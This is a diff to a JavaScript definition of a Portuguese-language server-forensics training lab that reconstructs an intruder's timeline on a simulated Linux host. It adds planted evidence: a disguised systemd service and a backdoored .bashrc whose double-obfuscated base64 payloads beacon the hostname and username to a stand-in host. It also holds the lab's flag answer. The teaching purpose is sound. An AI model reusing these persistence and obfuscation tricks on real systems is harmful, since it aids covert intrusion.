@@ -14,8 +14,14 @@ window.LABS = window.LABS || [];
     if (mi === 0 && h === 2) L.push(`Dec  3 02:17:01 srv-app CRON[${pid + 3}]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)`);
     pid += 7;
   }
+  /* o serviço falso que o invasor criou às 22:56:48 (o lab 4 abre o conteúdo dele) */
+  L.splice(2, 0, 'Dec  2 22:56:52 srv-app systemd[1]: Reloading.', 'Dec  2 22:56:52 srv-app systemd[1]: Started snapd-metrics.service - Snap Daemon Metrics.');
   L.push('Dec  3 08:02:11 srv-app systemd-logind[612]: New session 88 of user lia.');
   const SYSLOG = L.join('\n') + '\n';
+  /* as outras duas persistências (o mesmo conteúdo do lab 4, forense-ofuscacao.js) */
+  const B64_SVC = 'IyEvYmluL2Jhc2gKIyBzbmFwZCBtZXRyaWNzCkg9JChlY2hvIDcyNjU2YzYxNzkyZTYzNjQ2ZTJkNzU3MDY0NjE3NDY1MmU2NTc4NjE2ZDcwNmM2NTJlNmU2NTc0IHwgeHhkIC1yIC1wKQpQPTg0NDMKd2hpbGUgOjsgZG8KICBjdXJsIC1mc2sgImh0dHBzOi8vJEg6JFAvaGI/aD0kKGhvc3RuYW1lKSIgLW8gL2Rldi9udWxsCiAgc2xlZXAgMzAwCmRvbmUK';
+  const B64_RC = 'WTNWeWJDQXRabk5ySUNKb2RIUndjem92TDNKbGJHRjVMbU5rYmkxMWNHUmhkR1V1WlhoaGJYQnNaUzV1WlhRNk9EUTBNeTlyUDNVOUpGVlRSVklpSUMxdklDOWtaWFl2Ym5Wc2JBbz0=';
+  const BASHRC = '# ~/.bashrc: executed by bash(1) for non-login shells.\n\ncase $- in\n    *i*) ;;\n      *) return;;\nesac\n\nHISTCONTROL=ignoreboth\nshopt -s histappend\nHISTSIZE=1000\nHISTFILESIZE=2000\n\nalias ll=\'ls -alF\'\nalias la=\'ls -A\'\n\nif [ -f ~/.bash_aliases ]; then\n    . ~/.bash_aliases\nfi\n';
   const AUTH = [
     'Dec  2 22:38:51 srv-app sshd[40112]: Invalid user admin from 198.51.100.61 port 51022',
     'Dec  2 22:38:53 srv-app sshd[40112]: Failed password for invalid user admin from 198.51.100.61 port 51022 ssh2',
@@ -64,7 +70,8 @@ window.LABS = window.LABS || [];
         syslog: { uid: 104, groups: ['syslog', 'adm'], home: '/home/syslog' }
       },
       dirs: {
-        '/usr/local/sbin': { owner: 'root', ts: { m: '2026-12-02 22:51:37.482913540', a: '2026-12-03 08:02:30.111204873' } },
+        '/usr/local/sbin': { owner: 'root', ts: { m: '2026-12-02 22:51:37.482913540', a: '2026-12-03 08:02:30.111204873', b: '2026-04-11 10:14:03.512770431' } },
+        '/etc/systemd/system': { owner: 'root', ts: { m: '2026-12-02 22:56:48.902114775', b: '2026-04-11 10:14:03.512770431' } },
         '/etc/cron.d': { owner: 'root', ts: { m: '2026-12-02 22:53:02.118734520', a: '2026-12-03 09:10:01.004533812' } },
         '/var/log': { owner: 'root', group: 'syslog', mode: '775', ts: '2026-11-29 00:00:01.882104553' },
         '/home/suporte': { owner: 'suporte', mode: '750', ts: '2026-12-02 23:04:40.551277193' }
@@ -77,12 +84,15 @@ window.LABS = window.LABS || [];
         '/usr/bin/snap': { elf: { str: ['snapd 2.63', 'Go build ID'], pad: 4096 }, mode: '755', ts: '2024-04-08 15:21:44.000000000' },
         '/usr/local/sbin/snapd-helper': { elf: { str: ['UPX!', '$Info: This file is packed with the UPX executable packer $', 'CyberVisual: amostra didatica, sem codigo executavel'], pad: 6144 }, mode: '755',
           ts: { m: '2024-04-08 15:21:44.000000000', a: '2026-12-02 23:00:01.906247713', c: '2026-12-02 22:52:10.774102336', b: '2026-12-02 22:51:37.482913540' } },
-        '/etc/cron.d/snapd-refresh': { c: '# atualizações do snap\n*/10 * * * * root /usr/local/sbin/snapd-helper --sync >/dev/null 2>&1\n', ts: { m: '2026-12-02 22:53:02.118734520', a: '2026-12-03 09:10:01.004533812' } },
+        '/etc/cron.d/snapd-refresh': { c: '# atualizações do snap\n*/10 * * * * root /usr/local/sbin/snapd-helper --sync >/dev/null 2>&1\n', ts: { m: '2026-12-02 22:53:02.118734520', a: '2026-12-03 09:10:01.004533812', b: '2026-12-02 22:53:02.118734520' } },
         '/etc/cron.d/e2scrub_all': { c: '30 3 * * 0 root test -e /run/systemd/system || SERVICE_MODE=1 /usr/lib/x86_64-linux-gnu/e2fsprogs/e2scrub_all_cron\n', ts: '2025-03-10 11:02:19.000000000' },
         '/etc/cron.d/sysstat': { c: '5-55/10 * * * * root command -v debian-sa1 > /dev/null && debian-sa1 1 1\n', ts: '2025-06-02 08:40:55.000000000' },
-        '/home/suporte/.bash_history': { c: 'ls\ncd /var/www\ngit pull\nexit\n', owner: 'suporte', mode: '600', ts: { m: '2026-12-01 14:22:47.300418226' } },
+        '/home/suporte/.bash_history': { c: 'ls\ncd /var/www\ngit pull\nexit\n', owner: 'suporte', mode: '600', ts: { m: '2026-12-01 14:22:47.300418226', b: '2026-05-20 09:47:30.118204771' } },
+        '/home/suporte/.bashrc': { c: BASHRC + `(echo ${B64_RC} | base64 -d | base64 -d | bash) >/dev/null 2>&1 &\n`, owner: 'suporte', mode: '644', ts: { m: '2026-12-02 22:58:15.330790126', b: '2026-05-20 09:31:12.640218305' } },
+        '/etc/systemd/system/snapd-metrics.service': { c: `[Unit]\nDescription=Snap Daemon Metrics\nAfter=network-online.target\n\n[Service]\nType=simple\nExecStart=/bin/bash -c 'echo ${B64_SVC} | base64 -d | bash'\nRestart=always\nRestartSec=300\n\n[Install]\nWantedBy=multi-user.target\n`, ts: { m: '2026-12-02 22:56:48.902114775' } },
+        '/etc/systemd/system/sshd.service': { c: '[Unit]\nDescription=OpenBSD Secure Shell server\nAfter=network.target auditd.service\n\n[Service]\nExecStartPre=/usr/sbin/sshd -t\nExecStart=/usr/sbin/sshd -D $SSHD_OPTS\nRestart=on-failure\n\n[Install]\nWantedBy=multi-user.target\n', ts: '2026-04-11 10:20:31.000000000' },
         '/root/.bash_history': { c: 'apt update\napt upgrade -y\nsystemctl restart nginx\n', mode: '600', ts: '2026-11-18 10:41:09.442718050' },
-        '/home/lia/caso-0412/notas.txt': { c: 'Caso 0412 · srv-app · linha do tempo (horário de Brasília, -0300)\n\n- 22:47:03  ?\n- 22:49:12  ?\n- 22:51:37  ?\n- 22:53:02  ?\n- 23:00:01  ?\n', ts: '2026-12-03 08:05:40.310992114' }
+        '/home/lia/caso-0412/notas.txt': { c: 'Caso 0412 · srv-app · linha do tempo (horário de Brasília, -0300)\n\n- 22:47:03  ?\n- 22:49:12  ?\n- 22:51:37  ?\n- 22:53:02  ?\n- 22:56:48  ?\n- 22:58:15  ?\n- 23:00:01  ?\n', ts: '2026-12-03 08:05:40.310992114' }
       }
     },
     tasks: [
@@ -99,7 +109,7 @@ window.LABS = window.LABS || [];
         hint: "grep 'sudo:' /var/log/auth.log",
         ok: c => c.ok && /^grep\b/.test(c.line) && /COMMAND=\/bin\/bash/.test(c.out) },
       { t: 'O que mudou no disco', sol: "sudo find / -newermt '2026-12-02 22:47' -type f",
-        d: 'Todo arquivo guarda datas: <b>modificação</b> (mtime, o conteúdo mudou), <b>acesso</b> (atime), <b>mudança</b> (ctime, o conteúdo ou os metadados mudaram) e, nos sistemas de arquivos atuais, <b>criação</b> (birth). Liste os arquivos modificados depois do login do invasor: <code>sudo find / -newermt \'2026-12-02 22:47\' -type f</code> (<code>-newermt</code> compara a mtime com uma data; <code>-newer ARQUIVO</code> compara com a de outro arquivo). Além dos logs e das suas próprias notas do caso, apareceu um agendamento novo em <code>/etc/cron.d</code>.',
+        d: 'Todo arquivo guarda datas: <b>modificação</b> (mtime, o conteúdo mudou), <b>acesso</b> (atime), <b>mudança</b> (ctime, o conteúdo ou os metadados mudaram) e, nos sistemas de arquivos atuais, <b>criação</b> (birth). Liste os arquivos modificados depois do login do invasor: <code>sudo find / -newermt \'2026-12-02 22:47\' -type f</code> (<code>-newermt</code> compara a mtime com uma data; <code>-newer ARQUIVO</code> compara com a de outro arquivo). Além dos logs e das suas próprias notas do caso, aparecem três arquivos de sistema alterados durante a sessão do invasor: um agendamento novo em <code>/etc/cron.d</code> (22:53), um serviço do systemd, o <code>snapd-metrics.service</code> (22:56), e o <code>.bashrc</code> da conta suporte (22:58). Anote os três na linha do tempo. Neste lab você segue o agendamento; o próximo lab abre o serviço e o .bashrc.',
         hint: "sudo find / -newermt '2026-12-02 22:47' -type f",
         ok: c => c.ok && /^(sudo )?find\b.*-(newer|newermt|mmin|mtime)\b/.test(c.line) && /\/etc\/cron\.d\/snapd-refresh/.test(c.out) },
       { t: 'O que o agendamento roda', sol: 'cat /etc/cron.d/snapd-refresh',
@@ -115,7 +125,7 @@ window.LABS = window.LABS || [];
         hint: "sudo find / -newerct '2026-12-02 22:47' -type f",
         ok: c => c.ok && /^(sudo )?find\b.*-(newerc[mt]|newerB[mt]|cnewer|cmin|ctime)\b/.test(c.line) && /snapd-helper/.test(c.out) },
       { t: 'Quando a persistência começou', sol: 'grep snapd-helper /var/log/syslog',
-        d: 'O cron registra cada execução no syslog: <code>grep snapd-helper /var/log/syslog</code>. A primeira foi às <b>23:00:01</b>, e desde então ele roda a cada 10 minutos, inclusive agora. Repare que o <b>Access</b> do binário no <code>stat</code> também marca 23:00:01, a primeira vez que alguém o leu para executar. Com isso, a linha do tempo está completa: 22:47 login, 22:49 root, 22:51 binário gravado, 22:52 datas falsificadas, 22:53 agendamento criado, 23:00 primeira execução, 23:04 saída.',
+        d: 'O cron registra cada execução no syslog: <code>grep snapd-helper /var/log/syslog</code>. A primeira foi às <b>23:00:01</b>, e desde então ele roda a cada 10 minutos, inclusive agora. Repare que o <b>Access</b> do binário no <code>stat</code> também marca 23:00:01, a primeira vez que alguém o leu para executar. O mesmo syslog registra, às 22:56:52, o <code>Started snapd-metrics.service</code>: o serviço criado às 22:56:48 já subiu na hora. Esta é a linha do tempo que os logs e o find mostram: 22:47 login, 22:49 root, 22:51 binário gravado, 22:52 datas falsificadas, 22:53 agendamento criado, 22:56 serviço criado e iniciado, 22:58 .bashrc alterado, 23:00 primeira execução do cron, 23:04 saída. O lab seguinte aprofunda no serviço e no .bashrc.',
         hint: 'grep snapd-helper /var/log/syslog',
         ok: c => c.ok && /^(sudo )?grep\b.*syslog/.test(c.line) && /Dec  2 23:00:01 .*snapd-helper/.test(c.out) },
       { t: 'Enviar a flag', sol: 'submit CV{22:51:37}', flag: true,
@@ -123,6 +133,6 @@ window.LABS = window.LABS || [];
         hint: 'É a hora da linha Birth no stat do snapd-helper.',
         ok: c => /^CV\{(2026-12-02[ T])?22:51:37(\.\d+)?\}$/i.test(c.flag) }
     ],
-    end: 'Linha do tempo do caso 0412 (02/12, horário de Brasília): <b>25/11</b> reconhecimento do 198.51.100.61 (achado no log compactado); <b>22:41–22:46</b> senhas erradas para a conta suporte; <b>22:47:03</b> login com a senha certa; <b>22:49:12</b> sudo para um shell de root; <b>22:51:37</b> o binário snapd-helper é gravado (Birth); <b>22:52:10</b> as datas dele são falsificadas para abril de 2024 (Change); <b>22:53:02</b> o agendamento em /etc/cron.d é criado; <b>23:00:01</b> primeira execução pelo cron; <b>23:04:40</b> fim da sessão. As datas MAC e os logs contaram o que o histórico apagado não contou. Antes de mexer em qualquer coisa numa investigação real, preserve as evidências (cópia do disco e dos logs, com hash), porque até ler um arquivo pode mudar a data de acesso. No próximo lab você abre o que esse invasor deixou codificado.'
+    end: 'Linha do tempo do caso 0412 (02/12, horário de Brasília): <b>25/11</b> reconhecimento do 198.51.100.61 (achado no log compactado); <b>22:41–22:46</b> senhas erradas para a conta suporte; <b>22:47:03</b> login com a senha certa; <b>22:49:12</b> sudo para um shell de root; <b>22:51:37</b> o binário snapd-helper é gravado (Birth); <b>22:52:10</b> as datas dele são falsificadas para abril de 2024 (Change); <b>22:53:02</b> o agendamento em /etc/cron.d é criado; <b>22:56:48</b> um serviço falso do systemd (snapd-metrics.service) é criado e sobe às 22:56:52; <b>22:58:15</b> o .bashrc da conta suporte é alterado; <b>23:00:01</b> primeira execução pelo cron; <b>23:04:40</b> fim da sessão. As datas MAC e os logs contaram o que o histórico apagado não contou. Antes de mexer em qualquer coisa numa investigação real, preserve as evidências (cópia do disco e dos logs, com hash), porque até ler um arquivo pode mudar a data de acesso. No próximo lab você abre o que esse invasor deixou codificado.'
   });
 })();
